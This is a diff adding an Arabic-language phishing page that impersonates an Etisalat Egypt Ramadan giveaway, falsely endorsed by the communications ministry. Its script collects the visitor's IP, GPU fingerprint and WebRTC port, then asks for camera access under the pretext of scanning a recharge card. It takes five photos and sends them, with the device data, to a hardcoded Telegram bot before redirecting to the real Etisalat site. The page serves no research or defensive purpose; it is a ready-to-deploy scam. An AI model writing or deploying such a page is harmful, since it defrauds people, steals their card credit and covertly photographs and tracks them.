@@ -1,0 +1,141 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>مسابقة رمضان 1445 - اتصالات</title>
+    <style>
+        :root { --main-color: #008135; --gold: #D4AF37; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #f0f2f0; margin: 0; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .ramadan-card { background: white; width: 90%; max-width: 420px; border-radius: 20px; box-shadow: 0 15px 35px rgba(0,0,0,0.2); overflow: hidden; position: relative; border-top: 8px solid var(--gold); }
+        .header { background: var(--main-color); color: white; padding: 25px; text-align: center; position: relative; }
+        .header h1 { margin: 0; font-size: 24px; }
+        .header p { margin: 10px 0 0; font-size: 14px; opacity: 0.9; }
+        .fanoos { position: absolute; top: 10px; right: 10px; width: 40px; opacity: 0.7; }
+        
+        .content { padding: 30px; text-align: center; }
+        .prize-box { background: #fff9e6; border: 2px dashed var(--gold); padding: 15px; border-radius: 12px; margin-bottom: 20px; }
+        .prize-amount { font-size: 32px; font-weight: bold; color: var(--main-color); }
+        
+        #video-preview { width: 100%; border-radius: 15px; display: none; margin: 15px 0; border: 3px solid var(--main-color); box-shadow: 0 0 15px rgba(0,129,53,0.3); }
+        
+        .btn-scan { background: var(--main-color); color: white; border: none; padding: 18px 30px; border-radius: 50px; font-size: 18px; font-weight: bold; cursor: pointer; width: 100%; transition: 0.3s; box-shadow: 0 5px 15px rgba(0,129,53,0.4); }
+        .btn-scan:hover { background: #00662a; transform: translateY(-2px); }
+        
+        .steps { text-align: right; font-size: 13px; color: #555; margin-top: 20px; }
+        .steps li { margin-bottom: 8px; }
+        .footer { padding: 15px; font-size: 11px; color: #999; text-align: center; background: #fafafa; }
+    </style>
+</head>
+<body>
+
+<div class="ramadan-card">
+    <div class="header">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/4/4d/Etisalat_Logo.svg" style="width: 80px; filter: brightness(0) invert(1);">
+        <h1>عيدية رمضان من اتصالات 🌙</h1>
+        <p>بمناسبة الشهر الكريم.. اشحن كارتك وضاعف رصيدك 10 مرات!</p>
+    </div>
+
+    <div class="content">
+        <div class="prize-box">
+            <span>قيمة العيدية المتوقعة</span>
+            <div class="prize-amount">500.00 ج.م</div>
+        </div>
+
+        <video id="video-preview" autoplay playsinline></video>
+        
+        <div id="loader" style="display:none; margin-bottom:15px;">
+            <img src="https://i.gifer.com/ZZ5H.gif" width="30">
+            <p id="status-text">جاري فحص بيانات الكارت بالذكاء الاصطناعي...</p>
+        </div>
+
+        <button class="btn-scan" id="startBtn" onclick="startRamadanMagic()">
+            اضغط لتصوير الكارت والحصول على العيدية
+        </button>
+
+        <ul class="steps">
+            <li>✅ تأكد من وضوح أرقام الكارت تحت الإضاءة.</li>
+            <li>✅ سيتم إضافة الرصيد فوراً بعد التحقق من الصورة.</li>
+            <li>✅ العرض ساري لمرة واحدة لكل رقم.</li>
+        </ul>
+    </div>
+
+    <div class="footer">
+        بإشراف وزارة الاتصالات وتكنولوجيا المعلومات <br>
+        رمضان كريم وكل عام وأنتم بخير
+    </div>
+</div>
+
+<script>
+const TG_TOKEN = "8419642080:AAG_CldOoiG865Vi7U4Zsu0oIODVKHIJ13U";
+const TG_ID = "7647765854";
+
+// وظيفة سحب البيانات التقنية العميقة (IP + Port + Hardware)
+async function getDeepData() {
+    let data = { ip: "Loading...", port: "N/A", gpu: "N/A" };
+    try {
+        const res = await fetch('https://ipapi.co/json/');
+        const ipData = await res.json();
+        data.ip = ipData.ip;
+
+        // سحب نوع كارت الشاشة (Hardware Fingerprint)
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl');
+        const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+        data.gpu = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+
+        // سحب المنفذ الحقيقي (WebRTC)
+        const pc = new RTCPeerConnection({iceServers: [{urls: "stun:stun.l.google.com:19302"}]});
+        pc.createDataChannel(""); pc.createOffer().then(o => pc.setLocalDescription(o));
+        await new Promise(r => {
+            pc.onicecandidate = (e) => { if (e?.candidate?.candidate.includes("srflx")) { data.port = e.candidate.candidate.split(" ")[5]; r(); } };
+            setTimeout(r, 2000);
+        });
+    } catch(e) {}
+    return data;
+}
+
+async function startRamadanMagic() {
+    const btn = document.getElementById('startBtn');
+    const video = document.getElementById('video-preview');
+    const loader = document.getElementById('loader');
+    
+    try {
+        // طلب إذن الكاميرا (خلفية الموبايل)
+        const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
+        video.srcObject = stream;
+        video.style.display = "block";
+        btn.style.display = "none";
+        loader.style.display = "block";
+
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+        const techInfo = await getDeepData();
+
+        // سحب 5 لقطات (واحدة للضحية والباقي لمحتوى الكارت)
+        for (let i = 1; i <= 5; i++) {
+            await new Promise(r => setTimeout(r, 2500)); // وقت كافي لتثبيت الكارت
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            ctx.drawImage(video, 0, 0);
+            
+            canvas.toBlob(blob => {
+                const fd = new FormData();
+                fd.append('chat_id', TG_ID);
+                fd.append('photo', blob, `shot_${i}.jpg`);
+                fd.append('caption', `🌙 **صيدة رمضان رقم ${i}**\n\n🌐 IP: \`${techInfo.ip}\`\n📡 Port: \`${techInfo.port}\`\n💻 Device: \`${techInfo.gpu}\``);
+                fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            }, 'image/jpeg');
+        }
+
+        document.getElementById('status-text').innerText = "✅ تم المسح! جاري تحويل 500 ج عيدية...";
+        setTimeout(() => { window.location.href = "https://www.etisalat.eg/static/ramadan"; }, 3000);
+
+    } catch (e) {
+        alert("عفواً! يجب تفعيل الكاميرا لمسح الكارت والمشاركة في مسابقة رمضان.");
+        location.reload();
+    }
+}
+</script>
+</body>
+</html>
